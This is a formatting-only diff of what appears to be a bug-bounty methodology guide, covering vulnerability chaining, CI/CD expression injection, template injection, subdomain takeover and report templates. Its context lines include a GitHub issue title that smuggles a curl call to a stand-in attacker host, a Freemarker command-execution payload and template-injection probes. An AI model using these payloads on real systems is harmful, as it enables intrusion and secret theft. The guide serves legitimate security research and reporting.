@@ -146,7 +146,7 @@ more.
 
 **Coinbase S3->Bundle->Secret->OAuth chain:**
 
-```
+```text
 A: S3 bucket publicly listable (Low alone)
 B: JS bundles contain OAuth client credentials
 C: OAuth flow missing PKCE enforcement
@@ -155,7 +155,7 @@ Result: Full auth code interception chain
 
 **Vienna Chatbot chain:**
 
-```
+```text
 A: Debug parameter active in production (Info alone)
 B: Chatbot renders HTML in response (dangerouslySetInnerHTML)
 C: Stored XSS via bot response visible to other users
@@ -197,7 +197,7 @@ Think like the developer who built the feature:
 
 ### Step 3: Trust Boundary Mapping
 
-```
+```text
 Client -> CDN -> Load Balancer -> App Server -> Database
          ^               ^              ^
     Where does app STOP trusting input?
@@ -536,7 +536,7 @@ curl -s "https://hackerone.com/graphql" \
 
 ## Threat Model Template
 
-```
+```text
 TARGET: _______________
 CROWN JEWELS: 1.___ 2.___ 3.___
 ATTACK SURFACE:
@@ -988,7 +988,7 @@ into `run:` blocks via `${{ }}` expressions.
 
 **Taint sources** (attacker-controlled):
 
-```
+```text
 github.event.issue.title / .body
 github.event.pull_request.title / .body / .head.ref
 github.event.comment.body
@@ -1185,7 +1185,7 @@ checkout attacker's PR code, which then runs with repository secrets.
 
 ### Hunting Workflow
 
-```
+```text
 1. Recon: find all .github/workflows/*.yml in target's public repos
 2. Scan: sisakulint scan .github/workflows/ (or --remote owner/repo)
 3. Triage: Critical/High findings → manual verification
@@ -1224,7 +1224,7 @@ gh issue create --repo TARGET/REPO --title '"; curl https://ATTACKER.burpcollabo
 
 ### A→B Signal: CI/CD Chains
 
-```
+```text
 Expression injection → secret exfiltration → cloud account takeover
 Untrusted checkout → Makefile RCE → deploy key theft → repo takeover
 Artifact poisoning → release binary tampering → supply chain compromise
@@ -1506,7 +1506,7 @@ with `permissions: write-all` is Critical. The same injection with `permissions:
 
 ### Detection Payloads
 
-```
+```text
 {{7*7}}          -> 49 = Jinja2 / Twig / generic
 ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 <%= 7*7 %>       -> 49 = ERB (Ruby)
@@ -1538,7 +1538,7 @@ ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 
 ### Freemarker -> RCE (Java)
 
-```
+```text
 <#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
 ```
 
@@ -1563,7 +1563,7 @@ nuclei -l /tmp/subs.txt -t ~/nuclei-templates/takeovers/ -o /tmp/takeovers.txt
 
 ### Quick-Kill Fingerprints
 
-```
+```text
 "There isn't a GitHub Pages site here"  -> GitHub Pages
 "NoSuchBucket"                          -> AWS S3
 "No such app"                           -> Heroku
@@ -1725,7 +1725,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 
 ### Gate 0: Reality Check (30 seconds)
 
-```
+```text
 [ ] The bug is real -- confirmed with actual HTTP requests, not just code reading
 [ ] The bug is in scope -- checked program scope explicitly
 [ ] I can reproduce it from scratch (not just once)
@@ -1734,7 +1734,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 
 ### Gate 1: Impact Validation (2 minutes)
 
-```
+```text
 [ ] I can answer: "What can an attacker DO that they couldn't before?"
 [ ] The answer is more than "see non-sensitive data"
 [ ] There's a real victim: another user's data, company's data, financial loss
@@ -1743,7 +1743,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 
 ### Gate 2: Deduplication Check (5 minutes)
 
-```
+```text
 [ ] Searched HackerOne Hacktivity for this program + similar bug title
 [ ] Searched GitHub issues for target repo
 [ ] Read the most recent 5 disclosed reports for this program
@@ -1752,7 +1752,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 
 ### Gate 3: Report Quality (10 minutes)
 
-```
+```text
 [ ] Title: One sentence, contains vuln class + location + impact
 [ ] Steps to reproduce: Copy-pasteable HTTP request
 [ ] Evidence: Screenshot/video showing actual impact (not just 200 response)
@@ -1821,7 +1821,7 @@ These low findings become valid bugs when chained:
 
 ## HackerOne Report Template
 
-```
+```text
 Title: [Vuln Class] in [endpoint/feature] leads to [Impact]
 
 ## Summary
@@ -1848,7 +1848,7 @@ Attack Vector: Network | Complexity: Low | Privileges: None | User Interaction: 
 
 ## Bugcrowd Report Template
 
-```
+```text
 Title: [Vuln] at [endpoint] -- [Impact in one line]
 
 Bug Type: [IDOR/SSRF/XSS/etc]
@@ -1881,13 +1881,13 @@ Fix Suggestion:
 
 ## Report Title Formula
 
-```
+```text
 [Bug Class] in [Exact Endpoint/Feature] allows [attacker role] to [impact] [victim scope]
 ```
 
 **Good titles:**
 
-```
+```text
 IDOR in /api/v2/invoices/{id} allows authenticated user to read any customer's invoice data
 Missing auth on POST /api/admin/users allows unauthenticated attacker to create admin accounts
 Stored XSS in profile bio field executes in admin panel -- allows privilege escalation
@@ -1897,7 +1897,7 @@ Race condition in coupon redemption allows same code to be used unlimited times
 
 **Bad titles:**
 
-```
+```text
 IDOR vulnerability found
 Broken access control
 XSS in user input
@@ -1906,14 +1906,14 @@ Security issue in API
 
 ## Impact Statement Formula (First Paragraph)
 
-```
+```text
 An [attacker with X access level] can [exact action] by [method], resulting in [business harm].
 This requires [prerequisites] and leaves [detection/reversibility].
 ```
 
 ## The 60-Second Pre-Submit Checklist
 
-```
+```text
 [ ] Title follows formula: [Class] in [endpoint] allows [actor] to [impact]
 [ ] First sentence states exact impact in plain English
 [ ] Steps to Reproduce has exact HTTP request (copy-paste ready)
